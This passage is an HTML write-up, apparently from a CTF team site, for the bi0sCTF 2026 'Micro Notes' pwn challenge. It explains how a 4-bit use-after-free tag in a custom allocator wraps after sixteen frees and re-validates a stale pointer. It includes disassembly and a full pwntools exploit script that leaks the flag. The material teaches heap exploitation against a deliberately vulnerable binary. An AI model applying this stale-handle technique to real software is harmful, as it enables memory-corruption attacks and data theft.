@@ -1,0 +1,424 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>Micro Notes · bi0sCTF 2026 writeup · NxT_CTFs</title>
+<meta name="description" content="A hand-rolled allocator defends against use-after-free with a 4-bit per-slot tag that the free path bumps and the read path checks. Delete never clears the slot pointer, so freeing a chunk sixteen times wraps its tag back to a stale handle's value, re-validating an old pointer to a freed chunk and opening the heap." />
+<meta name="color-scheme" content="light dark" />
+<link rel="icon" href="../images/brand/logo-96.webp" type="image/webp" />
+<link rel="canonical" href="https://happycppd.github.io/NxTWebsite/writeups/micro-notes.html">
+<meta property="og:site_name" content="NxT_CTFs">
+<meta property="og:type" content="website">
+<meta property="og:title" content="Micro Notes · bi0sCTF 2026 writeup · NxT_CTFs">
+<meta property="og:description" content="A hand-rolled allocator defends against use-after-free with a 4-bit per-slot tag that the free path bumps and the read path checks. Delete never clears the slot pointer, so freeing a chunk sixteen times wraps its tag back to a stale handle's value, re-validating an old pointer to a freed chunk and opening the heap.">
+<meta property="og:url" content="https://happycppd.github.io/NxTWebsite/writeups/micro-notes.html">
+<meta property="og:image" content="https://happycppd.github.io/NxTWebsite/images/brand/logo-v2.png">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="preload" href="../fonts/atkinson-next-400-latin.woff2" as="font" type="font/woff2" crossorigin />
+<link rel="stylesheet" href="../css/fonts.css?v=aff0b62d" />
+<link rel="stylesheet" href="../css/base.css?v=5cd8b2cd" />
+<link rel="stylesheet" href="../css/components.css?v=9facc322" />
+<link rel="stylesheet" href="../css/pages.css?v=6cd80d54" />
+<script>document.documentElement.classList.add('js');</script>
+
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+
+<header class="top">
+  <div class="wrap">
+    <a class="brand" href="../index.html"><img src="../images/brand/logo-96.webp" alt="" width="34" height="34" />NxT_CTFs</a>
+    <nav aria-label="Main">
+      <ul>
+        <li><a href="../writeups.html" aria-current="page">Writeups</a></li>
+        <li><a href="../events/index.html">Events</a></li>
+        <li><a href="../index.html#team">Team</a></li>
+      </ul>
+    </nav>
+  </div>
+</header>
+
+<main class="page-main" id="main">
+  <div class="wrap">
+  <nav class="crumbs" aria-label="Breadcrumb"><a href="../writeups.html">Writeups</a><span aria-hidden="true">&nbsp;/&nbsp;</span><a href="../events/bi0sctf-2026.html">bi0sCTF 2026</a><span aria-hidden="true">&nbsp;/&nbsp;</span><span>Micro Notes</span></nav>
+  <div class="wu" id="wu" data-level="hints" style="margin-top:20px">
+    <article class="wu-main">
+      <header class="wu-head">
+        <h1>Micro Notes</h1>
+        <p class="wu-deck">A 4-bit UAF tag that wraps after sixteen frees</p>
+        <dl class="facts">
+          <div><dt>Event</dt><dd><a href="../events/bi0sctf-2026.html">bi0sCTF 2026</a></dd></div>
+          <div><dt>Category</dt><dd>Pwn</dd></div>
+          <div><dt>Difficulty</dt><dd>Medium for us<span class="meta" title="Custom allocator with a per-slot anti-UAF tag; the 4-bit tag wraps after sixteen frees and the delete handler never clears the pointer, so a stale handle becomes valid again.">Rated by team</span></dd></div>
+          
+        </dl>
+        <section class="chall" aria-labelledby="chall-h">
+          <h2 class="sech" id="chall-h">The challenge</h2>
+          <div class="chall-desc"><p>glibc allocator is too bloated for our notes app so we made our own simple secure allocator.</p>
+</div>
+          <dl class="chall-facts"><div class="chall-files"><dt>File</dt><dd><ul><li><code>handout.zip</code></li></ul></dd></div><div><dt>Instance</dt><dd>Live instance<span class="meta">Offline since the event ended</span></dd></div></dl>
+        </section>
+      </header>
+
+      <section class="tldr" id="tldr" aria-labelledby="tldr-h" data-spoil="solution">
+        <h2 class="sech" id="tldr-h">TL;DR</h2>
+        <p>A hand-rolled allocator defends against use-after-free with a 4-bit per-slot tag that the free path bumps and the read path checks. Delete never clears the slot pointer, so freeing a chunk sixteen times wraps its tag back to a stale handle's value, re-validating an old pointer to a freed chunk and opening the heap.</p>
+      </section>
+
+      <div class="locked" id="wuLock" hidden><span>The walkthrough is hidden in challenge mode.</span><button class="btn btn-ghost btn-sm" type="button">Show the walkthrough</button></div>
+
+      <section id="path" data-spoil="solution">
+        <div class="path-h"><h2 class="sech">Attack path</h2><p class="muted small">Follow the route from first look to the flag. Select a stop to jump to that section.</p></div>
+        <ol class="route route-h" style="--n:5">
+          <li><a class="stop" href="#recon" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">1</text></svg><span class="lbl">Recon</span></a></li>
+          <li><a class="stop" href="#the-allocator-and-its-guard" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">2</text></svg><span class="lbl">The allocator and its guard</span></a></li>
+          <li><a class="stop" href="#the-bug" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">3</text></svg><span class="lbl">The bug</span></a></li>
+          <li><a class="stop" href="#dead-ends" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">4</text></svg><span class="lbl">Dead ends</span></a></li>
+          <li><a class="stop" href="#exploit" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">5</text></svg><span class="lbl">Exploit</span></a></li>
+        </ol>
+      </section>
+
+      <div class="prose" id="wuBody" data-spoil="solution">
+<h2 id="summary"><a class="wu-anchor" href="#summary" aria-hidden="true">#</a>Summary</h2>
+<p>A small notebook app that replaces the glibc allocator with a hand-written one living
+on top of a single <code>mmap</code> arena. To defend against use-after-free it keeps a per-pointer
+&quot;tag&quot; that the free path bumps and the read path re-checks. The tag is four bits wide and
+is stored per slot, and the menu handler that deletes a note never clears the slot&#39;s
+pointer. Freeing the same chunk sixteen times wraps its tag back to the value a stale
+handle still carries, so an old pointer to a freed chunk is accepted again. From there the
+app&#39;s own &quot;Sync&quot; feature hands us the flag: it allocates a chunk, copies a global buffer
+holding the flag into it, and throws the handle away while we still hold a valid one.</p>
+<h2 id="recon"><a class="wu-anchor" href="#recon" aria-hidden="true">#</a>Recon</h2>
+<p>The handout is a single binary plus a <code>Dockerfile</code> and <code>entrypoint.sh</code>:</p>
+<figure class="wu-code wu-code-output" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-1" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-1"><code class="language-text">Dockerfile   ubuntu:24.04 + socat
+entrypoint   echo &quot;$FLAG&quot; &gt; /home/ctf/flag.txt; chmod 440; socat ... EXEC:/home/ctf/chall</code></pre>
+      
+    </figure><p>so the service forks the binary per connection and the flag sits in <code>/home/ctf/flag.txt</code>
+(not readable to us), then gets read into the process at startup.</p>
+<p><code>chall</code> is PIE, full RELRO, canary, NX, and built with CET (<code>IBT</code>, <code>SHSTK</code>), and it is
+<strong>not stripped</strong>, which hands over the whole design for free:</p>
+<figure class="wu-code wu-code-output" data-lines="18">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-2" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-2"><code class="language-text">$ nm chall | grep -E 'T |b ' | sort
+0000000000001220 T main
+0000000000001550 T add_note
+00000000000016b0 T edit_note
+0000000000001800 T read_note
+0000000000001900 T delete_note
+00000000000019b0 T sync_note
+0000000000001bc0 T tagcheck
+0000000000001ed0 T tagmalloc
+00000000000020a0 T tagfree
+0000000000001c40 T add_chunk
+0000000000001ce0 T combino
+0000000000001de0 T get_heeped
+0000000000001a60 t my_sbrk
+00000000000050e0 b notes
+0000000000005080 b flag
+0000000000005060 b synced
+00000000000051a0 b slot_array</code></pre>
+      
+    </figure><p>Two things jump out. There is a custom allocator (<code>my_sbrk</code>, <code>get_heeped</code>, <code>tagmalloc</code>,
+<code>tagfree</code>, <code>combino</code>) and there is a <code>flag</code> global in <code>.bss</code> next to the <code>notes</code> array.
+The menu:</p>
+<figure class="wu-code wu-code-output" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-3" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-3"><code class="language-text">1. Add Note   2. Edit Note   3. Read Note   4. Delete Note   5. Exit   6. Sync</code></pre>
+      
+    </figure><p><code>notes</code> is an array of 20 pointers; every handler validates the index against <code>0x13</code>, so
+indices 0 through 19 are in range.</p>
+<h2 id="the-allocator-and-its-guard"><a class="wu-anchor" href="#the-allocator-and-its-guard" aria-hidden="true">#</a>The allocator and its guard</h2>
+<p>From <code>tagmalloc</code> the model is straightforward. There is one arena obtained by <code>mmap</code>, and
+<code>my_sbrk</code> carves a bump pointer out of it. Every chunk carries an 8-byte header before the
+user pointer <code>p</code>:</p>
+<ul>
+<li><code>size</code> at <code>p-8</code>, low bit = in-use flag</li>
+<li><code>prev_size</code> at <code>p-0x10</code></li>
+</ul>
+<p>Freed chunks go on a doubly-linked free list (<code>fd</code> at <code>p+0</code>, <code>bk</code> at <code>p+8</code>), <code>add_chunk</code>
+splits a chunk when the remainder is larger than <code>0x80</code>, and <code>combino</code> coalesces with the
+next chunk when it is free. A <code>0x50</code> request is rounded up to a <code>0x60</code> size class.</p>
+<p>The &quot;secure&quot; part is a fixed table <code>slot_array</code> of 60 entries, each 16 bytes: a pointer and
+a one-byte tag. <code>tagmalloc</code> returns a <strong>tagged pointer</strong>, the tag in the top nibble:</p>
+<figure class="wu-code" data-lines="4">
+      <figcaption>
+        
+        <span class="wu-code-lang">c</span>
+        <button type="button" class="wu-copy" data-copy="#code-4" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-4"><code class="language-c"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-comment">// tagmalloc, tail</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">slot = slot_lookup(chunk);      <span class="hljs-comment">// find/create the slot for this address</span></span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">tag  = slot-&gt;tag;               <span class="hljs-comment">// read the slot&#x27;s current tag byte</span></span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc"><span class="hljs-keyword">return</span> (tag &lt;&lt; <span class="hljs-number">0x3c</span>) | chunk;   <span class="hljs-comment">// pack it into the high nibble</span></span></span></code></pre>
+      
+    </figure><p><code>tagcheck</code> and <code>tagfree</code> strip the top nibble to get the real address, look the address up
+in <code>slot_array</code>, and compare the stored tag byte against the tags embedded in the handle.
+Mismatch prints <code>UAF detected!</code> and exits. <code>tagfree</code> is where the counter moves:</p>
+<figure class="wu-code" data-lines="5">
+      <figcaption>
+        
+        <span class="wu-code-lang">asm</span>
+        <button type="button" class="wu-copy" data-copy="#code-5" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-5"><code class="language-asm"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-comment">; tagfree, after validation</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc"><span class="hljs-keyword">movzx</span> <span class="hljs-built_in">eax</span>, <span class="hljs-built_in">byte</span> [<span class="hljs-built_in">rsi</span>+<span class="hljs-number">8</span>]    <span class="hljs-comment">; eax = current tag</span></span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc"><span class="hljs-keyword">add</span>   <span class="hljs-built_in">eax</span>, <span class="hljs-number">1</span></span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc"><span class="hljs-keyword">and</span>   <span class="hljs-built_in">eax</span>, <span class="hljs-number">0xf</span>             <span class="hljs-comment">; new tag = (tag + 1) &amp; 0xf</span></span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc"><span class="hljs-keyword">mov</span>   <span class="hljs-built_in">byte</span> [<span class="hljs-built_in">rsi</span>+<span class="hljs-number">8</span>], <span class="hljs-built_in">al</span>     <span class="hljs-comment">; store it back</span></span></span></code></pre>
+      
+    </figure><p>So the tag is a 4-bit generation counter, held per slot, incremented on every free.</p>
+<h2 id="the-bug"><a class="wu-anchor" href="#the-bug" aria-hidden="true">#</a>The bug</h2>
+<p>Two decisions turn the guard into a liability.</p>
+<p>First, <code>delete_note</code> never clears the handle:</p>
+<figure class="wu-code" data-lines="6">
+      <figcaption>
+        
+        <span class="wu-code-lang">asm</span>
+        <button type="button" class="wu-copy" data-copy="#code-6" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-6"><code class="language-asm"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-comment">; delete_note</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc"><span class="hljs-keyword">mov</span>  <span class="hljs-built_in">eax</span>, [<span class="hljs-built_in">rsp</span>+<span class="hljs-number">4</span>]          <span class="hljs-comment">; index (checked &lt;= 0x13)</span></span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc"><span class="hljs-keyword">lea</span>  <span class="hljs-built_in">rdx</span>, [<span class="hljs-built_in">rip</span>+notes]</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc"><span class="hljs-keyword">mov</span>  <span class="hljs-built_in">rdi</span>, [<span class="hljs-built_in">rdx</span>+<span class="hljs-built_in">rax</span>*<span class="hljs-number">8</span>]      <span class="hljs-comment">; notes[idx], the tagged pointer</span></span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc"><span class="hljs-keyword">call</span> tagfree               <span class="hljs-comment">; free it ...</span></span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc">                           <span class="hljs-comment">; ... and return. notes[idx] is left untouched.</span></span></span></code></pre>
+      
+    </figure><p>So after a delete, <code>notes[idx]</code> still holds a valid-looking tagged pointer to a chunk that
+is now on the free list.</p>
+<p>Second, the tag is <strong>per slot</strong>, not per allocation. It authenticates &quot;address + tag&quot;, and
+the tag for a given address only ever moves forward one step per free. A handle that
+carries tag <code>t</code> is accepted whenever the slot&#39;s current tag byte is <code>t</code>. Since the space is
+four bits, the tag cycles 0..15. Free the same chunk sixteen times and the counter lands
+back on the value the stale handle already has, and <code>tagcheck</code> happily validates it.</p>
+<p>Getting the chunk to be reused by our own operations is trivial: <code>add_note</code> calls
+<code>tagmalloc(0x50)</code> and, as long as that one freed <code>0x60</code> chunk is the only fitting free
+block, first-fit returns it every time. So:</p>
+<ol>
+<li><code>add(0, &quot;AAAA&quot;)</code> allocates chunk <code>A</code> at <code>notes[0]</code>, slot tag 0, handle <code>A|0</code>.</li>
+<li><code>delete(0)</code> frees it, slot tag becomes 1. <code>notes[0]</code> still reads <code>A|0</code>.</li>
+<li>Fifteen rounds of <code>add(1, ...)</code> / <code>delete(1)</code> reuse <code>A</code> and bump the tag on each free:
+1 -&gt; 2 -&gt; ... -&gt; 16 -&gt; 0. After this, <code>A</code> is on the free list with slot tag 0, and
+<code>notes[0] == A|0</code> is once again tag-valid.</li>
+<li><code>sync()</code>.</li>
+</ol>
+<p><code>sync_note</code> is the giveaway:</p>
+<figure class="wu-code" data-lines="11">
+      <figcaption>
+        
+        <span class="wu-code-lang">asm</span>
+        <button type="button" class="wu-copy" data-copy="#code-7" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-7"><code class="language-asm"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-comment">; sync_note</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc"><span class="hljs-keyword">cmp</span>   <span class="hljs-built_in">dword</span> [<span class="hljs-built_in">rip</span>+synced], <span class="hljs-number">0</span></span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc"><span class="hljs-keyword">jne</span>   already            <span class="hljs-comment">; one-shot</span></span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc"><span class="hljs-keyword">mov</span>   <span class="hljs-built_in">dword</span> [<span class="hljs-built_in">rip</span>+synced], <span class="hljs-number">1</span></span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc"><span class="hljs-keyword">mov</span>   <span class="hljs-built_in">edi</span>, <span class="hljs-number">0x50</span></span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc"><span class="hljs-keyword">call</span>  tagmalloc          <span class="hljs-comment">; &lt;- returns A (first fit)</span></span></span>
+<span class="wu-line" data-line="7"><span class="wu-ln">7</span><span class="wu-lc"><span class="hljs-keyword">movdqa</span> <span class="hljs-built_in">xmm0</span>, [<span class="hljs-built_in">rip</span>+flag]      <span class="hljs-comment">; the flag lives at 0x5080</span></span></span>
+<span class="wu-line" data-line="8"><span class="wu-ln">8</span><span class="wu-lc"><span class="hljs-keyword">movups</span> [<span class="hljs-built_in">rax</span>],   <span class="hljs-built_in">xmm0</span></span></span>
+<span class="wu-line" data-line="9"><span class="wu-ln">9</span><span class="wu-lc"><span class="hljs-keyword">movdqa</span> <span class="hljs-built_in">xmm1</span>, [<span class="hljs-built_in">rip</span>+flag+<span class="hljs-number">0x10</span>]</span></span>
+<span class="wu-line" data-line="10"><span class="wu-ln">10</span><span class="wu-lc"><span class="hljs-keyword">movups</span> [<span class="hljs-built_in">rax</span>+<span class="hljs-number">0x10</span>], <span class="hljs-built_in">xmm1</span></span></span>
+<span class="wu-line" data-line="11"><span class="wu-ln">11</span><span class="wu-lc">... five <span class="hljs-number">16</span>-<span class="hljs-built_in">byte</span> copies total ...</span></span></code></pre>
+      
+    </figure><p>It allocates 0x50 bytes, copies the global <code>flag</code> buffer (0x50 bytes) into it, and discards
+the returned handle. Because <code>sync</code> runs right after step 3, <code>tagmalloc</code> returns <code>A</code>, and
+the flag is written into the exact chunk our stale <code>notes[0]</code> points at.</p>
+<ol start="5">
+<li><code>read(0)</code> validates <code>A|0</code> through <code>tagcheck</code> and then does a raw <code>write(1, ptr, 0x50)</code>:</li>
+</ol>
+<figure class="wu-code" data-lines="7">
+      <figcaption>
+        
+        <span class="wu-code-lang">asm</span>
+        <button type="button" class="wu-copy" data-copy="#code-8" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-8"><code class="language-asm"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-comment">; read_note</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc"><span class="hljs-keyword">mov</span>  <span class="hljs-built_in">rdi</span>, [<span class="hljs-built_in">rbp</span>+<span class="hljs-built_in">rax</span>*<span class="hljs-number">8</span>]      <span class="hljs-comment">; notes[idx]</span></span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc"><span class="hljs-keyword">call</span> tagcheck              <span class="hljs-comment">; passes now</span></span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc"><span class="hljs-keyword">mov</span>  <span class="hljs-built_in">edx</span>, <span class="hljs-number">0x50</span></span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc"><span class="hljs-keyword">mov</span>  <span class="hljs-built_in">edi</span>, <span class="hljs-number">1</span></span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc"><span class="hljs-keyword">mov</span>  <span class="hljs-built_in">rsi</span>, <span class="hljs-built_in">rax</span></span></span>
+<span class="wu-line" data-line="7"><span class="wu-ln">7</span><span class="wu-lc"><span class="hljs-keyword">call</span> write                 <span class="hljs-comment">; dumps the flag</span></span></span></code></pre>
+      
+    </figure><p>The flag lands in the socket.</p>
+<p>There is no libc dependency anywhere in the chain and no <button type="button" class="wu-gloss" data-def="Address Space Layout Randomization: randomizes memory addresses each run to make exploits harder to write reliably.">ASLR</button> dependence: the allocator is
+deterministic and every address involved is one we allocated ourselves. The whole thing is
+just a stale handle, sixteen frees, and the app&#39;s own copy-the-flag primitive.</p>
+<h2 id="dead-ends"><a class="wu-anchor" href="#dead-ends" aria-hidden="true">#</a>Dead ends</h2>
+<p>My first read was that the tag scheme actually worked. The names <code>tagcheck</code>/<code>tagfree</code> and
+the <code>UAF detected!</code> string make it look like a real mitigation, so I spent a while hunting
+for a bug elsewhere: the <code>edit_note</code> path, an off-by-one in the index check, the split in
+<code>tagmalloc</code>. None of those panned out, because the intended bug is not a memory-safety
+error in the allocator at all. It is the handle discipline around it.</p>
+<p>I also reached for the classic unlink first, corrupting the <code>fd</code>/<code>bk</code> of the freed chunk
+to get an arbitrary write. That works, since the free-list insert and <code>combino</code> are
+attacker-influenced, but there is no need for it. Once I noticed <code>sync_note</code> copying <code>flag</code>
+into a fresh <code>0x50</code> allocation, the shortest path became &quot;make that allocation land on a
+chunk I still hold a valid handle to&quot;. The sixteen-free wrap is just the cheapest way to
+force the tag comparison to succeed; the same UAF also gives a heap leak (reading a free
+chunk&#39;s <code>fd</code>/<code>bk</code>) and, by editing those pointers, the unlink write, if you want to do it
+the long way.</p>
+<p>One detail that briefly looked like a problem: <code>tagmalloc</code> zeroes the chunk it hands back
+(<code>memset(chunk, 0, size-0x10)</code>). That runs before <code>sync</code> copies the flag in, so it does not
+matter, because the flag is written last.</p>
+<h2 id="exploit"><a class="wu-anchor" href="#exploit" aria-hidden="true">#</a>Exploit</h2>
+<p>The final script drives the menu, does the sixteen frees, syncs, and greps the leak:</p>
+<figure class="wu-code is-collapsible" data-lines="32">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-9" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-9"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-keyword">from</span> pwn <span class="hljs-keyword">import</span> *</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">io = remote(HOST, PORT) <span class="hljs-keyword">if</span> args.REMOTE <span class="hljs-keyword">else</span> process(<span class="hljs-string">&#x27;./chall&#x27;</span>, cwd=<span class="hljs-string">&#x27;.&#x27;</span>)</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc"><span class="hljs-keyword">def</span> <span class="hljs-title function_">add</span>(<span class="hljs-params">idx, data</span>):</span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc">    io.sendlineafter(<span class="hljs-string">b&#x27;&gt;&gt;&#x27;</span>, <span class="hljs-string">b&#x27;1&#x27;</span>)</span></span>
+<span class="wu-line" data-line="7"><span class="wu-ln">7</span><span class="wu-lc">    io.sendlineafter(<span class="hljs-string">b&#x27;Enter index:&#x27;</span>, <span class="hljs-built_in">str</span>(idx).encode())</span></span>
+<span class="wu-line" data-line="8"><span class="wu-ln">8</span><span class="wu-lc">    io.sendlineafter(<span class="hljs-string">b&#x27;Enter note:&#x27;</span>, data)</span></span>
+<span class="wu-line" data-line="9"><span class="wu-ln">9</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="10"><span class="wu-ln">10</span><span class="wu-lc"><span class="hljs-keyword">def</span> <span class="hljs-title function_">delete</span>(<span class="hljs-params">idx</span>):</span></span>
+<span class="wu-line" data-line="11"><span class="wu-ln">11</span><span class="wu-lc">    io.sendlineafter(<span class="hljs-string">b&#x27;&gt;&gt;&#x27;</span>, <span class="hljs-string">b&#x27;4&#x27;</span>)</span></span>
+<span class="wu-line" data-line="12"><span class="wu-ln">12</span><span class="wu-lc">    io.sendlineafter(<span class="hljs-string">b&#x27;Enter index:&#x27;</span>, <span class="hljs-built_in">str</span>(idx).encode())</span></span>
+<span class="wu-line" data-line="13"><span class="wu-ln">13</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="14"><span class="wu-ln">14</span><span class="wu-lc"><span class="hljs-keyword">def</span> <span class="hljs-title function_">read</span>(<span class="hljs-params">idx</span>):</span></span>
+<span class="wu-line" data-line="15"><span class="wu-ln">15</span><span class="wu-lc">    io.sendlineafter(<span class="hljs-string">b&#x27;&gt;&gt;&#x27;</span>, <span class="hljs-string">b&#x27;3&#x27;</span>)</span></span>
+<span class="wu-line" data-line="16"><span class="wu-ln">16</span><span class="wu-lc">    io.sendlineafter(<span class="hljs-string">b&#x27;Enter index:&#x27;</span>, <span class="hljs-built_in">str</span>(idx).encode())</span></span>
+<span class="wu-line" data-line="17"><span class="wu-ln">17</span><span class="wu-lc">    io.recvuntil(<span class="hljs-string">b&#x27;content&gt; &#x27;</span>)</span></span>
+<span class="wu-line" data-line="18"><span class="wu-ln">18</span><span class="wu-lc">    <span class="hljs-keyword">return</span> io.recv(<span class="hljs-number">0x50</span>)</span></span>
+<span class="wu-line" data-line="19"><span class="wu-ln">19</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="20"><span class="wu-ln">20</span><span class="wu-lc"><span class="hljs-keyword">def</span> <span class="hljs-title function_">sync</span>():</span></span>
+<span class="wu-line" data-line="21"><span class="wu-ln">21</span><span class="wu-lc">    io.sendlineafter(<span class="hljs-string">b&#x27;&gt;&gt;&#x27;</span>, <span class="hljs-string">b&#x27;6&#x27;</span>)</span></span>
+<span class="wu-line" data-line="22"><span class="wu-ln">22</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="23"><span class="wu-ln">23</span><span class="wu-lc">add(<span class="hljs-number">0</span>, <span class="hljs-string">b&#x27;AAAA&#x27;</span>)          <span class="hljs-comment"># chunk A, slot tag 0, notes[0] = A|0</span></span></span>
+<span class="wu-line" data-line="24"><span class="wu-ln">24</span><span class="wu-lc">delete(<span class="hljs-number">0</span>)                <span class="hljs-comment"># tag -&gt; 1, notes[0] keeps A|0</span></span></span>
+<span class="wu-line" data-line="25"><span class="wu-ln">25</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="26"><span class="wu-ln">26</span><span class="wu-lc"><span class="hljs-keyword">for</span> _ <span class="hljs-keyword">in</span> <span class="hljs-built_in">range</span>(<span class="hljs-number">15</span>):      <span class="hljs-comment"># tag 1 -&gt; ... -&gt; 0 (mod 16); A ends free, handle valid</span></span></span>
+<span class="wu-line" data-line="27"><span class="wu-ln">27</span><span class="wu-lc">    add(<span class="hljs-number">1</span>, <span class="hljs-string">b&#x27;BBBB&#x27;</span>)</span></span>
+<span class="wu-line" data-line="28"><span class="wu-ln">28</span><span class="wu-lc">    delete(<span class="hljs-number">1</span>)</span></span>
+<span class="wu-line" data-line="29"><span class="wu-ln">29</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="30"><span class="wu-ln">30</span><span class="wu-lc">sync()                   <span class="hljs-comment"># tagmalloc(0x50) returns A and copies `flag` into it</span></span></span>
+<span class="wu-line" data-line="31"><span class="wu-ln">31</span><span class="wu-lc">leak = read(<span class="hljs-number">0</span>)           <span class="hljs-comment"># tagcheck(A|0) passes; write(1, A, 0x50)</span></span></span>
+<span class="wu-line" data-line="32"><span class="wu-ln">32</span><span class="wu-lc"><span class="hljs-built_in">print</span>(re.search(<span class="hljs-string">rb&#x27;bi0sctf\{[^}]*\}&#x27;</span>, leak).group(<span class="hljs-number">0</span>).decode())</span></span></code></pre>
+      <button type="button" class="wu-code-more" aria-expanded="false" data-more="+20 lines" data-less="show less">+20 lines</button>
+    </figure><p>I ran it against the shipped binary with a local <code>flag.txt</code>, and against a build of the
+shipped <code>Dockerfile</code> (Ubuntu 24.04, socat front end) to make sure it behaved the same on
+the container&#39;s glibc rather than only on my host. Both printed the flag from the same
+sixteen-free sequence.</p>
+<figure class="wu-code wu-code-output" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-10" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-10"><code class="language-text">[+] FLAG: bi0sctf{…}</code></pre>
+      
+    </figure><h2 id="notes"><a class="wu-anchor" href="#notes" aria-hidden="true">#</a>Notes</h2>
+<ul>
